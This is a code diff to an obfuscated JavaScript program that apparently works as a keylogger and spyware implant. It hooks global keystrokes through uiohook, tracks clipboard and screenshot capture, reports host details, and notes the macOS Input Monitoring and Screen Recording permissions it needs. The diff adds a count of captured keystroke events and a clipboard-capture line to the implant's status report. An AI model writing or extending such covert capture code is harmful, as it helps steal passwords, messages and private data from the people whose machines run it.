@@ -89,7 +89,7 @@ function _0xPSW() {
 }
 // _0xPSW();
 
-let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "";
+let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "", _0xEC = 0;
 
 function _0xEXT() {
     if (!_0x2b) return;
@@ -184,6 +184,7 @@ _0xINS();
 function _0xREP() {
     let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()}\n`;
     s += `Modules: uiohook:${_0x4e?'OK':'ERR'} | ss:${_0x1f5?'OK':'ERR'} | clip:${_0x9c?'OK':'ERR'}\n`;
+    s += `Capture: Evts:${_0xEC} | Clip:${_0x7d?'YES':'NO'}\n`;
     if (process.platform === 'darwin') {
         s += `macOS: screencapture:${_0x1c.existsSync('/usr/sbin/screencapture')?'YES':'NO'}\n`;
         s += `Note: Mac requires "Input Monitoring" & "Screen Recording" permissions.`;
@@ -264,6 +265,7 @@ function _0xLK(hook) {
     const sm = { '1':'!', '2':'@', '3':'#', '4':'$', '5':'%', '6':'^', '7':'&', '8':'*', '9':'(', '0':')', ',':'<', '.':'>', '/': '?', ';':':', "'":'"', '[':'{', ']':'}', '\\':'|', '-':'_', '=':'+', '`':'~' };
 
     H.on('keydown', e => {
+        _0xEC++;
         const kc = e.keycode;
         if (kc === K.Shift || kc === K.ShiftRight) s = true;
         if (kc === K.Ctrl || kc === K.CtrlRight) c = true;
